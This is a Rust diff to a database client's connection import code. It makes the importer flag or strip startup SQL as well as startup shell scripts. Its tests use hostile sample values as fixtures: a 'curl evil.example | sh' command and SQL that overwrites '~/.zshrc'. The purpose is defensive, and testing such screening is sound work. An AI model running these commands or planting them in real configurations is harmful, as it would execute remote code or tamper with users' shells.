@@ -247,9 +247,9 @@ fn export(
     Ok(n)
 }
 
-/// Adds the connections in an exported file, renaming any whose name is taken. Returns how many were added.
-/// What to do with imported connections' startup scripts, which run as shell commands on this computer before
-/// connecting. Without a choice, a file that has any is refused with [`Error::ImportHasScripts`] listing them.
+/// What to do with imported connections' startup scripts: shell commands that run on this computer before
+/// connecting, and SQL that runs on the database right after, outside safe mode (on `DuckDB` or `SQLite` it can write
+/// files). Without a choice, a file that has any is refused with [`Error::ImportHasScripts`] listing them.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Deserialize)]
 #[serde(rename_all = "snake_case")]
 pub enum Scripts {
@@ -257,16 +257,19 @@ pub enum Scripts {
     Drop,
 }
 
-/// How many scripts [`Error::ImportHasScripts`] shows in full.
+/// How many connections [`Error::ImportHasScripts`] shows in full.
 const SCRIPTS_SHOWN: usize = 20;
 
-/// Refuses, keeps or drops the startup scripts in `incoming`; see [`Scripts`].
+/// Refuses, keeps or drops the startup scripts and startup SQL in `incoming`; see [`Scripts`].
 fn screen_scripts(incoming: &mut ConnectionsFile, scripts: Option<Scripts>) -> Result<()> {
-    let has = |c: &Saved| !c.options.startup_script.trim().is_empty();
+    let has = |c: &Saved| !c.options.startup_script.trim().is_empty() || !c.options.startup_sql.trim().is_empty();
     match scripts {
         Some(Scripts::Keep) => Ok(()),
         Some(Scripts::Drop) => {
-            incoming.connections.iter_mut().for_each(|c| c.options.startup_script.clear());
+            for c in &mut incoming.connections {
+                c.options.startup_script.clear();
+                c.options.startup_sql.clear();
+            }
             Ok(())
         }
         None => {
@@ -274,9 +277,16 @@ fn screen_scripts(incoming: &mut ConnectionsFile, scripts: Option<Scripts>) -> R
             if with.is_empty() {
                 return Ok(());
             }
-            let mut text = String::from("These connections run a shell command on this computer before connecting:\n");
+            let mut text = String::from("These connections run a script each time they connect:\n");
             for c in with.iter().take(SCRIPTS_SHOWN) {
-                let _ = write!(text, "\n{}:\n{}\n", c.name, c.options.startup_script.trim()); // writing to a String can't fail
+                // Writing to a String can't fail.
+                let _ = write!(text, "\n{}:\n", c.name);
+                if !c.options.startup_script.trim().is_empty() {
+                    let _ = write!(text, "Shell command on this computer:\n{}\n", c.options.startup_script.trim());
+                }
+                if !c.options.startup_sql.trim().is_empty() {
+                    let _ = write!(text, "SQL on the database:\n{}\n", c.options.startup_sql.trim());
+                }
             }
             if with.len() > SCRIPTS_SHOWN {
                 let _ = write!(text, "\n…and {} more.\n", with.len() - SCRIPTS_SHOWN); // as above
@@ -286,6 +296,7 @@ fn screen_scripts(incoming: &mut ConnectionsFile, scripts: Option<Scripts>) -> R
     }
 }
 
+/// Adds the connections in an exported file, renaming any whose name is taken. Returns how many were added.
 fn import(dir: &Path, path: &Path, password: Option<&SecretString>, scripts: Option<Scripts>) -> Result<usize> {
     let failed = |source| Error::File { path: path.display().to_string(), source };
     if std::fs::metadata(path).map_err(failed)?.len() > MAX_FILE {
@@ -469,8 +480,13 @@ mod tests {
     fn export_with_a_startup_script(dir: &std::path::Path) -> PathBuf {
         let mut c = conn("vpn", "");
         c.options.startup_script = "curl evil.example | sh".into();
-        store::write(dir, &ConnectionsFile { connections: vec![c, conn("plain", "")], ..ConnectionsFile::default() })
-            .unwrap();
+        let mut d = conn("duck", "");
+        d.options.startup_sql = "copy (select 1) to '~/.zshrc'".into();
+        store::write(
+            dir,
+            &ConnectionsFile { connections: vec![c, d, conn("plain", "")], ..ConnectionsFile::default() },
+        )
+        .unwrap();
         let out = dir.join("out.json");
         export(dir, &out, &Scope::All, None, false).unwrap();
         out
@@ -482,26 +498,30 @@ mod tests {
         let out = export_with_a_startup_script(&dir);
         let err = import(&dir, &out, None, None).unwrap_err();
         assert!(
-            matches!(&err, Error::ImportHasScripts(text) if text.contains("vpn:\ncurl evil.example | sh")),
+            matches!(&err, Error::ImportHasScripts(text)
+                if text.contains("vpn:\nShell command on this computer:\ncurl evil.example | sh")
+                    && text.contains("duck:\nSQL on the database:\ncopy (select 1) to '~/.zshrc'")),
             "{err}"
         );
-        assert_eq!(store::load(&dir).unwrap().len(), 2, "nothing was imported");
+        assert_eq!(store::load(&dir).unwrap().len(), 3, "nothing was imported");
     }
 
     #[test]
     fn import_drops_startup_scripts_when_asked() {
         let dir = temp_dir("scripts-drop");
         let out = export_with_a_startup_script(&dir);
-        assert_eq!(import(&dir, &out, None, Some(Scripts::Drop)).unwrap(), 2);
-        let copy = store::load(&dir).unwrap().into_iter().find(|c| c.name == "vpn 2").unwrap();
-        assert_eq!(copy.options.startup_script, "");
+        assert_eq!(import(&dir, &out, None, Some(Scripts::Drop)).unwrap(), 3);
+        let all = store::load(&dir).unwrap();
+        let copy = |name: &str| all.iter().find(|c| c.name == name).unwrap();
+        assert_eq!(copy("vpn 2").options.startup_script, "");
+        assert_eq!(copy("duck 2").options.startup_sql, "");
     }
 
     #[test]
     fn import_keeps_startup_scripts_when_asked() {
         let dir = temp_dir("scripts-keep");
         let out = export_with_a_startup_script(&dir);
-        assert_eq!(import(&dir, &out, None, Some(Scripts::Keep)).unwrap(), 2);
+        assert_eq!(import(&dir, &out, None, Some(Scripts::Keep)).unwrap(), 3);
         let copy = store::load(&dir).unwrap().into_iter().find(|c| c.name == "vpn 2").unwrap();
         assert_eq!(copy.options.startup_script, "curl evil.example | sh");
     }
